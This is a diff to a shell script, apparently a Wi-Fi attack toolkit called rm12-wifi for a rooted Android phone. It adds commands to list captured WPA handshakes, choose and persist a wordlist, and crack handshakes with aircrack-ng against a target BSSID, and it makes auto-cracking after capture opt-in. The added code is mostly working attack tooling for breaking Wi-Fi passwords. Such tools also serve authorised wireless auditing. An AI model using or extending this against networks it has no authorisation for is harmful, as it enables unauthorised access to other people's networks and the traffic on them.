@@ -710,6 +710,133 @@ default_wordlist() {
     return 1
 }
 
+# Persisted wordlist choice (on /data, survives reboot) and the handshake index
+# that `crack` selects from. Both live on persistent flash, not tmpfs.
+WL_CONF="/data/local/tmp/.rm12_wordlist"
+HS_LIST="/data/local/tmp/.rm12_hslist"
+
+# The chroot wordlist to use: the saved choice if it still exists, else the
+# first sensible default found in the chroot.
+get_wordlist() {
+    local w
+    if [ -f "$WL_CONF" ]; then
+        w=$(cat "$WL_CONF" 2>/dev/null)
+        if [ -n "$w" ] && run_chroot "[ -f '$w' ]" 2>/dev/null; then echo "$w"; return 0; fi
+    fi
+    default_wordlist
+}
+
+# Build a numbered index (index|path) of saved handshakes; echo the count.
+list_hs_files() {
+    : > "$HS_LIST"
+    local i=0 f
+    for f in "$SDCARD_CAP"/*.cap; do
+        [ -f "$f" ] || continue
+        i=$((i + 1)); printf '%s|%s\n' "$i" "$f" >> "$HS_LIST"
+    done
+    echo "$i"
+}
+
+# [v] View captured handshakes — a readable numbered table.
+cmd_list_hs() {
+    local n; n=$(list_hs_files)
+    if [ "${n:-0}" -eq 0 ]; then
+        echo "[i] No saved handshakes in $SDCARD_CAP yet. Capture one first (rm12 -> [c])."
+        return 0
+    fi
+    echo ""
+    printf "  \033[1m%-3s %-15s %-22s %-17s %9s\033[0m\n" "#" "DATE" "ESSID" "BSSID" "SIZE"
+    echo "  ------------------------------------------------------------------------------"
+    local idx path base essid bssid date sz
+    while IFS='|' read -r idx path; do
+        base=$(basename "$path")
+        essid=$(echo "$base" | sed -n 's/^hs_\(.*\)_\([0-9A-Fa-f-]\{17\}\)_\([0-9]\{8\}-[0-9]\{6\}\)\.cap$/\1/p')
+        bssid=$(echo "$base" | sed -n 's/^hs_\(.*\)_\([0-9A-Fa-f-]\{17\}\)_\([0-9]\{8\}-[0-9]\{6\}\)\.cap$/\2/p' | tr '-' ':')
+        date=$(echo  "$base" | sed -n 's/^hs_\(.*\)_\([0-9A-Fa-f-]\{17\}\)_\([0-9]\{8\}-[0-9]\{6\}\)\.cap$/\3/p')
+        [ -z "$essid" ] && essid="$base"
+        sz=$(ls -l "$path" 2>/dev/null | awk '{print $5}')
+        printf "  %-3s %-15s %-22.22s %-17s %9s\n" "$idx" "${date:-?}" "$essid" "${bssid:-?}" "${sz:-?}"
+    done < "$HS_LIST"
+    echo ""
+}
+
+# [w] Select the wordlist (persists the choice). With an arg, set it directly.
+cmd_wordlist() {
+    if [ -n "$1" ]; then
+        if run_chroot "[ -f '$1' ]" 2>/dev/null; then
+            printf '%s' "$1" > "$WL_CONF"; echo "[OK] Wordlist set: $1"
+        else
+            echo "[!] Not found in chroot: $1"
+        fi
+        return
+    fi
+    local cur tmpL n i f sel pick
+    cur=$(get_wordlist)
+    tmpL="/data/local/tmp/.rm12_wllist"
+    run_chroot "ls -S /root/*.txt /root/*.lst /usr/share/wordlists/*.txt /usr/share/wordlists/*.txt.gz /usr/share/wordlists/*.lst 2>/dev/null" \
+        | tr -d '\r' | sed '/^$/d' | awk '!seen[$0]++' > "$tmpL"
+    n=$(grep -c . "$tmpL" 2>/dev/null)
+    if [ "${n:-0}" -eq 0 ]; then echo "[!] No wordlists found in chroot (/root, /usr/share/wordlists)."; return 1; fi
+    echo ""
+    echo "  Current wordlist: ${cur:-<none set>}"
+    echo "  Available (largest first):"
+    i=0
+    while IFS= read -r f; do i=$((i + 1)); printf "   %2s) %s\n" "$i" "$f"; done < "$tmpL"
+    echo ""
+    printf "  Select # (Enter = keep current, q = cancel): "
+    read -r sel
+    case "$sel" in
+        ""|q|Q) echo "[*] Kept: ${cur:-<none>}"; return 0 ;;
+    esac
+    pick=$(sed -n "${sel}p" "$tmpL" 2>/dev/null)
+    [ -z "$pick" ] && { echo "[!] Invalid selection."; return 1; }
+    printf '%s' "$pick" > "$WL_CONF"
+    echo "[OK] Wordlist set: $pick"
+}
+
+# [k] Crack a saved handshake. Interactive (pick from the list) or crack <#|path>
+# [wordlist]. Runs the capped aircrack (nice 19, 2 cores) in the FOREGROUND with
+# the live progress UI; Ctrl+C stops it. The cap keeps the phone UI responsive.
+cmd_crack() {
+    local sel="$1" wl="$2" path base bssid cc bflag n
+    n=$(list_hs_files)
+    if [ "${n:-0}" -eq 0 ]; then
+        echo "[i] No saved handshakes to crack. Capture one first (rm12 -> [c])."
+        return 1
+    fi
+    if [ -z "$sel" ]; then
+        cmd_list_hs
+        printf "  Crack which # (q to cancel): "
+        read -r sel
+        case "$sel" in ""|q|Q) echo "[*] Cancelled."; return 0 ;; esac
+    fi
+    case "$sel" in
+        /*)       path="$sel" ;;
+        *[!0-9]*) path="$sel" ;;
+        *)        path=$(awk -F'|' -v k="$sel" '$1==k{print $2; exit}' "$HS_LIST") ;;
+    esac
+    if [ -z "$path" ] || [ ! -f "$path" ]; then echo "[!] Handshake not found: $sel"; return 1; fi
+    [ -z "$wl" ] && wl="$(get_wordlist)"
+    if [ -z "$wl" ]; then echo "[!] No wordlist set. Pick one: rm12 -> [w] (or rm12-wifi wordlist)."; return 1; fi
+    base=$(basename "$path")
+    bssid=$(echo "$base" | sed -n 's/^hs_.*_\([0-9A-Fa-f-]\{17\}\)_[0-9-]*\.cap$/\1/p' | tr '-' ':')
+    cc="$CHROOT_HS/.crackme.cap"
+    run_chroot "mkdir -p $CHROOT_HS" >/dev/null 2>&1
+    cp "$path" "$CHROOT$cc" 2>/dev/null || { echo "[!] Could not stage cap into chroot."; return 1; }
+    echo ""
+    echo "[*] Cracking: $base"
+    [ -n "$bssid" ] && echo "    BSSID   : $bssid"
+    echo "    Wordlist: $wl"
+    echo "    Capped to 2 cores at nice 19 — the phone UI stays responsive. Ctrl+C to stop."
+    echo ""
+    bflag=""; [ -n "$bssid" ] && bflag="-b $bssid"
+    case "$wl" in
+        *.gz) run_chroot "zcat '$wl' | nice -n 19 aircrack-ng -p 2 $bflag -w - '$cc'" ;;
+        *)    run_chroot "nice -n 19 aircrack-ng -p 2 $bflag -w '$wl' '$cc'" ;;
+    esac
+    run_chroot "rm -f '$cc'" >/dev/null 2>&1
+}
+
 # All-channel airodump scan -> ranked rows: clients<TAB>ssid<TAB>bssid<TAB>ch<TAB>pwr
 scan_aps() {
     local dur="${1:-18}"
@@ -872,9 +999,16 @@ capture_hs() {   # bssid channel essid [wordlist]
         cp "$CHROOT$CHROOT_HS/hs-clean.cap" "$out" 2>/dev/null || cp "$CHROOT$CHROOT_HS/hs-01.cap" "$out" 2>/dev/null
         echo "[OK] Saved -> $out"
         analyze_hs "$CHROOT_HS/hs-01.cap" "$bssid" "$essid"
-        [ -z "$wl" ] && wl="$(default_wordlist)"
-        if [ -n "$wl" ]; then crack_bg "$bssid" "$out" "$wl" "$nm"
-        else echo "[i] No wordlist in chroot; crack later: aircrack-ng -w <list> -b $bssid '$out'"; fi
+        # Cracking is OPT-IN. By default we save & stop; the human cracks it when
+        # they choose, from the menu (rm12 -> [k]) or `rm12-wifi crack`. Auto-crack
+        # only runs when RM12_AUTOCRACK=1 (the menu's capture option can set it).
+        if [ "${RM12_AUTOCRACK:-0}" = "1" ]; then
+            [ -z "$wl" ] && wl="$(get_wordlist)"
+            if [ -n "$wl" ]; then crack_bg "$bssid" "$out" "$wl" "$nm"
+            else echo "[i] auto-crack on, but no wordlist set (rm12-wifi wordlist)."; fi
+        else
+            echo "[i] Not cracking (auto-crack off). Crack it: rm12 -> [k], or 'rm12-wifi crack'."
+        fi
         return 0
     fi
     echo "[!] No usable handshake for $bssid (no crackable pair; client idle/absent or 802.11w)."
@@ -919,9 +1053,12 @@ capture_all() {   # [wordlist]
         [ -n "$eh" ] && essid=$(printf "$(echo "$eh" | sed 's/\(..\)/\\x\1/g')" 2>/dev/null)
         if validate_hs "$CHROOT_HS/mass-01.cap" "$bssid" "$essid"; then
             echo "  [✓] ${essid:-<hidden>} ($bssid) — usable"
-            if [ -n "$wl" ]; then
-                nm=$(echo "${essid:-net}" | tr -c 'A-Za-z0-9.-' '_' | tr -s '_' | sed 's/_*$//' | cut -c1-24)
-                crack_bg "$bssid" "$out" "$wl" "${nm}_$(echo "$bssid" | tr ':' '-')"
+            if [ "${RM12_AUTOCRACK:-0}" = "1" ]; then
+                [ -z "$wl" ] && wl="$(get_wordlist)"
+                if [ -n "$wl" ]; then
+                    nm=$(echo "${essid:-net}" | tr -c 'A-Za-z0-9.-' '_' | tr -s '_' | sed 's/_*$//' | cut -c1-24)
+                    crack_bg "$bssid" "$out" "$wl" "${nm}_$(echo "$bssid" | tr ':' '-')"
+                fi
             fi
         fi
     done
@@ -1045,6 +1182,9 @@ case "${1:-status}" in
     hop)     cmd_hop "$2" "$3" ;;
     scan-aps)     cmd_scan_aps ;;
     handshake|hs) cmd_handshake "$2" "$3" ;;
+    list-hs|handshakes|hs-list) cmd_list_hs ;;
+    crack)        cmd_crack "$2" "$3" ;;
+    wordlist|wl)  cmd_wordlist "$2" ;;
     hs-check|check) cmd_hs_check "$2" "$3" "$4" ;;
     managed) cmd_managed ;;
     cleanup|panic|stop) cmd_cleanup ;;
@@ -1053,7 +1193,7 @@ case "${1:-status}" in
     ota)     cmd_ota "$2" ;;
     reset)   cmd_reset ;;
     *)
-        echo "Usage: rm12-wifi <status | scan-rank | scan-aps | handshake [ssid|bssid|all] [wordlist] | hs-check <cap> [bssid] [essid] | mon [auto|ch|freq] [fps] | tx-rate <1-1000> | tune <ch|freq> | hop | health | safety | ota [status|block|unblock] | managed | cleanup | reset>"
+        echo "Usage: rm12-wifi <status | scan-rank | scan-aps | handshake [ssid|bssid|all] [wordlist] | list-hs | crack [#|cap] [wordlist] | wordlist [path] | hs-check <cap> [bssid] [essid] | mon [auto|ch|freq] [fps] | tx-rate <1-1000> | tune <ch|freq> | hop | health | safety | ota [status|block|unblock] | managed | cleanup | reset>"
         exit 1
         ;;
 esac
